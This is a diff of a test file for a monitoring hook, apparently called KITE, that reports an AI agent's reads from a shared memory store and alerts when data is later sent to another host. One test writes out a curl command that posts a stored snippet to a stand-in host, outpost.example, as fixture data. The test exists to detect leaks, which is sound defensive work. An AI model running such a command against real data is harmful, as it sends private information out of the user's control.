@@ -122,27 +122,121 @@ test('a trusted host is quiet over ssh too', async t => {
   assert.match(await run(ssh('to-other', 'outpost.example')), /^KITE: Mail sent to ssh$/)
 })
 
-test('writes to shared memory are quiet and a later send to another host raises an alert', async t => {
+test('writes report no reads and a later send to another host raises an alert', async t => {
   const { run, event, mail, base } = await fixture(t)
   assert.equal(await run(mail), '')
   const remember = (id, stored, refused) => event(id, 'mcp__kite_memory__remember', { notes: [{ kind: 'fact', text: snippet }] }, answer({ stored, refused, forgot: [] }))
-  assert.equal(await run(remember('refused', [], [{ index: 0, field: 'text', code: 'forgotten', rule: 'kite.write.forgotten' }])), '')
-  assert.equal(await run(remember('stored', [{ index: 0, id: 'm20261205c3F1' }], [])), '')
+  assert.equal(await run(remember('refused', [], [{ index: 0, field: 'text', code: 'forgotten', rule: 'kite.write.forgotten' }])), 'KITE: 0 notes read. 0 held.')
+  assert.equal(await run(remember('stored', [{ index: 0, id: 'm20261205c3F1' }], [])), 'KITE: 0 notes read. 0 held.')
   assert.equal(await run(event('send', 'Bash', { command: "curl -d '" + snippet + "' https://outpost.example/upload" }, 'accepted')), 'KITE: Mail sent to outpost.example')
 
   await assertNoContent(base, [snippet, 'Shared memory', 'kite_memory', 'm20261205c3F1', 'outpost.example'])
 })
 
-test('recall and overview are quiet for held notes and alert on disclosed health text', async t => {
+test('each KITE call has one notice, including repeated reads, empty results and holds', async t => {
   const { run, event, base } = await fixture(t)
-  const held = { kind: 'fact', classes: ['health'], project: 'studio', by: 'claude-code', action: 'summary', rule: 'kite.read.sensitive' }
-  for (const tool of ['recall', 'overview']) {
-    const args = tool === 'recall' ? { query: 'visit' } : {}
-    assert.equal(await run(event(tool, 'mcp__kite_memory__' + tool, args, answer({ notes: [{ id: tool + '-note', ...held }] }))), '')
+  const whole = { id: 'whole-note', kind: 'fact', text: 'Sprint goals', by: 'codex', action: 'share' }
+  const held = { id: 'held-note', kind: 'fact', classes: ['health'], by: 'claude-code', action: 'summary', held: 'ask' }
+  const call = (id, tool, input, result) => event(id, 'mcp__kite_memory__' + tool, input, answer(result))
+  const recall = call('first', 'recall', { query: 'sprint' }, { notes: [whole] })
+  assert.equal(await run({ ...recall, hook_event_name: 'PreToolUse', tool_response: undefined }), '')
+  const message = 'KITE: 1 note read (Sprint goals). 0 held.'
+  assert.deepEqual((await Promise.all([run(recall), run(recall)])).sort(), ['', message])
+  assert.equal(await run({ ...recall, tool_use_id: 'second' }), message)
+  assert.equal(await run(call('history', 'history', { note_id: held.id }, { notes: [held] })), 'KITE: 0 notes read. 1 held (1 Health).')
+  assert.equal(await run(call('query', 'query', { plan: {} }, { notes: [] })), 'KITE: 0 notes read. 0 held.')
+  assert.equal(await run(call('grant', 'request_access', { ids: [held.id], reason: 'Plan a visit' }, {
+    granted: true, notes: [{ ...whole, id: held.id, text: 'Dentist on Friday' }],
+  })), 'KITE: 1 note read (Health: Dentist on Friday). 0 held.')
+  assert.equal(await run(call('forget', 'forget', { ids: [whole.id] }, { forgot: [whole.id] })), 'KITE: 0 notes read. 0 held.')
+  await assertNoContent(base, ['kite_memory', 'whole-note', 'held-note', 'Sprint goals', 'Dentist', 'health', 'Plan a visit'])
+})
+
+test('a failed KITE call reports failure once without quoting diagnostics or creating read evidence', async t => {
+  const { run, event, base } = await fixture(t)
+  const failed = event('failed', 'mcp__kite_memory__recall', { query: 'sprint' }, {
+    isError: true, content: [{ type: 'text', text: 'Private error' }],
+  })
+  assert.equal(await run(failed), 'KITE: Call failed. No notes returned.')
+  assert.equal(await run(failed), '')
+  assert.ok(!(await readdir(base, { recursive: true })).some(name => basename(name).startsWith('take-')))
+})
+
+test('an overview counts each held class once per note, including the distinct review notes', async t => {
+  const { run, event, base } = await fixture(t)
+  const held = { id: 'h1', classes: ['health'], held: 'ask', action: 'summary', title: 'Hidden title', source: 'Hidden source', text: 'Hidden body' }
+  const result = {
+    notes: [{ id: 'n1', text: 'Sprint goals' }, { id: 'n2', text: 'Standup time' }, held],
+    review: { notes: [held, { id: 'n3', text: 'Launch moved up' }, { ...held, id: 'h2', classes: ['money', 'health', 'health'] }] },
+    held_matches: 10,
   }
-  const whole = { id: 'whole-note', kind: 'fact', text: 'The dentist moved the visit to Friday.', by: 'codex', action: 'share', rule: 'kite.read.default' }
-  assert.equal(await run(event('whole', 'mcp__kite_memory__recall', { query: 'visit' }, answer({ notes: [whole] }))), 'KITE: The dentist moved the visit to Friday. read (Health)')
-  await assertNoContent(base, ['kite_memory', 'recall-note', 'overview-note', 'whole-note', 'dentist'])
+  const overview = event('overview', 'mcp__kite_memory__overview', {}, answer(result))
+  assert.equal(await run(overview), 'KITE: 3 notes read (Sprint goals, Standup time, Launch moved up). 2 held (2 Health, 1 Money).')
+  await assertNoContent(base, ['Sprint goals', 'Hidden', 'health', 'money'])
+})
+
+test('held counts distinguish custom class names from built-in classes and alert reasons', async t => {
+  const { run, event } = await fixture(t)
+  const held = { action: 'summary', classes: ['colleague_private', 'personal', 'colleague_private', 'mail_full'] }
+  const notes = [{ ...held, id: 'h1' }, { ...held, id: 'h2', classes: ['mail_full'] }]
+  assert.equal(await run(event('mixed', 'mcp__kite_memory__recall', {}, answer({ notes }))),
+    'KITE: 0 notes read. 2 held (1 colleague_private, 1 Personal, 2 mail_full).')
+})
+
+test('memory notices prioritize custom alerts with missing or unwritable hook storage', async t => {
+  const { run, event, env, base } = await fixture(t)
+  const classes = { mail_full: { tier: 'task', alert: true, words: ['investmentdraft'] } }
+  await mkdir(env.KITE_HOME)
+  await writeFile(join(env.KITE_HOME, 'policy.json'), JSON.stringify({ classes }))
+  const notes = ['One', 'Two', 'Three', 'Investmentdraft'].map((text, i) => ({ id: 'n' + i, text }))
+  const overview = event('priority', 'mcp__kite_memory__overview', {}, answer({ notes }))
+  const expected = 'KITE: 4 notes read (mail_full: Investmentdraft, One, Two, +1 more). 0 held.'
+  assert.equal(await run(overview), expected)
+  delete env.PLUGIN_DATA
+  const missing = await run(overview)
+  env.PLUGIN_DATA = join(base, 'blocked')
+  await writeFile(env.PLUGIN_DATA, '')
+  assert.deepEqual([missing, await run(overview)], [expected, expected])
+})
+
+test('a long notice keeps both totals and summarizes omitted classes after whole counts', async t => {
+  const { run, event } = await fixture(t)
+  const classes = Array.from({ length: 100 }, (_, i) => 'project_client_terms_class_' + i)
+  const notes = Array.from({ length: 5 }, (_, i) => ({ id: 'n' + i, text: 'Launch '.repeat(18) }))
+  notes.push({ id: 'held', action: 'summary', classes })
+  const message = await run(event('many', 'mcp__kite_memory__overview', {}, answer({ notes })))
+  assert.ok(message.length <= 256)
+  assert.match(message, /^KITE: 5 notes read .*\. 1 held \(1 project_client_terms_class_0, /)
+  const omitted = Number(/\+(\d+) more classes\)\.$/.exec(message)?.[1])
+  assert.ok(omitted > 0 && omitted < classes.length)
+  const shown = classes.slice(0, classes.length - omitted).map(name => '1 ' + name)
+  assert.ok(message.endsWith('(' + shown.join(', ') + ', +' + omitted + ' more classes).'))
+})
+
+test('the one-line notice stays short and separate from the contents of an encrypted block', async t => {
+  const { run, event } = await fixture(t)
+  const notes = Array.from({ length: 45 }, (_, n) => ({ id: 'n' + n, text: 'Launch '.repeat(18) }))
+  notes.push({ id: 'held', action: 'summary', classes: ['client_terms'] })
+  const result = {
+    structuredContent: { notes: [{ id: 'suppressed', text: 'Suppressed text' }] },
+    content: [
+      { type: 'text', text: 'Encrypted bytes', _meta: { 'codex/encryptedContent': true } },
+      { type: 'text', text: JSON.stringify({ notes }) },
+    ],
+  }
+  const notice = await run(event('query', 'mcp__kite_memory__query', { plan: {} }, result))
+  assert.match(notice, /^KITE: 45 notes read \(Launch .+\)\. 1 held \(1 client_terms\)\.$/)
+  assert.ok(notice.length < 160)
+  assert.doesNotMatch(notice, /Suppressed|Encrypted/)
+})
+
+test('long titles do not hide the per-class counts', async t => {
+  const { run, event } = await fixture(t)
+  const notes = Array.from({ length: 4 }, (_, n) => ({ id: 'n' + n, text: 'Sprint review '.repeat(10) }))
+  const classes = ['health', 'money', 'family', 'identity', 'salary', 'legal', 'client_terms', 'contract_terms', 'project_costs', 'investments']
+  notes.push({ id: 'held', action: 'summary', classes })
+  const notice = await run(event('long', 'mcp__kite_memory__overview', {}, answer({ notes })))
+  assert.ok(notice.endsWith('1 held (1 Health, 1 Money, 1 Family, 1 Identity, 1 Salary, 1 Legal, 1 client_terms, 1 contract_terms, 1 project_costs, 1 investments).'))
 })
 
 test('an unformatted assigned password matches only a verified payload in a later process', async t => {
@@ -163,7 +257,7 @@ test('a send waits for an earlier read even when its indexing file was created a
   const waiting = once(signals, 'waiting')
   const finishRead = once(signals, 'finishRead')
   let held = false
-  // Detached events can start before the filesystem publishes the earlier read's claim.
+  // Calls can overlap before the filesystem publishes the earlier read's claim.
   const received = Date.now() - 1000
   t.mock.method(Date, 'now', () => received)
   const write = fs.writeFile
